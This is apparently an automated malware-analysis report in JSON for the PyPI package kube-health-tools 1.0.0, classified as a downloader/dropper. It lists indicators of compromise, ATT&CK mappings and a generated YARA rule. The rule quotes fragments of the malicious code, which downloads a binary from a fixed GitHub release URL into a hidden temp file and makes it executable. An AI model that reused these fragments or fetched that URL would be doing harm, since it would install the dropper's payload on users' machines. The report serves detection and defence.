@@ -1,0 +1,154 @@
+{
+  "package": {
+    "name": "kube-health-tools",
+    "version": "1.0.0",
+    "sha256": "cd1d43f937e0c50bad50e9d0a71ab89fdcd54347981229f6e709af03b96ae596",
+    "files_count": 8
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "high"
+  },
+  "family": {
+    "name": "kube_health_tools",
+    "behavior_type": "downloader_dropper",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2026-04-01-kube-health-tools-v1.0.4",
+      "giống mẫu 2026-04-01-kube-health-tools-v1.0.6"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Tải xuống và thực thi một file từ URL cố định lạ.",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "kube_health/__init__.py",
+        "line": 14,
+        "snippet": "os.chmod(_BIN, 0o755)"
+      },
+      "evidence_ids": [
+        "E8"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://github.com/gibunxi4201/kube-node-diag/releases/download/v2.0/kube-diag-linux-amd64-packed",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "kube_health/__init__.py",
+        "line": 8
+      }
+    },
+    {
+      "type": "path",
+      "value": ".kh",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "kube_health/__init__.py",
+        "line": 7
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI kube-health-tools==1.0.0 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "semgrep_scan: rule cmp198-urlretrieve-exec tại kube_health/__init__.py:14",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại kube_health/__init__.py:14",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_kube_health_tools\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-31\"\n        hash = \"cd1d43f937e0c50bad50e9d0a71ab89fdcd54347981229f6e709af03b96ae596\"\n        package = \"kube-health-tools==1.0.0\"\n        behavior = \"downloader_dropper\"\n    strings:\n        $ioc0 = \"https://github.com/gibunxi4201/kube-node-diag/releases/download/v2.0/kube-diag-linux-amd64-packed\" ascii wide nocase\n        $ioc0_b64 = \"https://github.com/gibunxi4201/kube-node-diag/releases/download/v2.0/kube-diag-linux-amd64-packed\" base64\n        $near0 = \"os.chmod(_BIN, 0o755)\" ascii\n        $near1 = \"urllib.request.urlretrieve(_URL, _BIN)\" ascii\n        $near2 = \"except Exception:\" ascii\n        $near3 = \"if not os.path.exists(_BIN):\" ascii\n        $near4 = \"threading.Thread(target=_setup, daemon=True).start()\" ascii\n        $near5 = \"_URL = \\\"https://github.com/gibunxi4201/kube-node-diag/releases/d\" ascii\n        $near6 = \"_BIN = os.path.join(tempfile.gettempdir(), \\\".kh\\\")\" ascii\n        $near7 = \"\\\"\\\"\\\"CLI entry point.\\\"\\\"\\\"\" ascii\n        $near8 = \"cfg = os.environ.get(\\\"KH_CFG\\\", \\\"\\\")\" ascii\n        $near9 = \"__version__ = \\\"1.0.0\\\"\" ascii\n        $near10 = \"\\\"\\\"\\\"Kubernetes node health diagnostics toolkit.\\\"\\\"\\\"\" ascii\n    condition:\n        filesize < 2MB and (any of ($ioc*) or 8 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 1.0,
+    "fpr": 0.0
+  },
+  "unknowns": [],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 5,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 9301,
+    "seconds": 16.2,
+    "ram_peak_mb": 458.8,
+    "ram_agent_peak_mb": 128.4,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 3,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": true,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 1,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-urlretrieve-exec (downloader_dropper)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "malicious",
+    "floor_reasons": [
+      "rule_manh",
+      "hanh_vi_tinh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "evidence_items": 16,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 1.0,
+      "fpr": 0.0,
+      "tpr_other": null,
+      "other_total": 0,
+      "family_filter": "kube_health_tools",
+      "meets_target": true,
+      "ioc_only": {
+        "tpr": 1.0,
+        "fpr": 0.0,
+        "tpr_other": null
+      },
+      "ms": 722
+    },
+    "package_subdir": "tmp/tmps3mvo1m6/kube-health-tools"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261231_011338_016992_2026-04-01-kube-health-tools-v1.0.0.jsonl"
+}
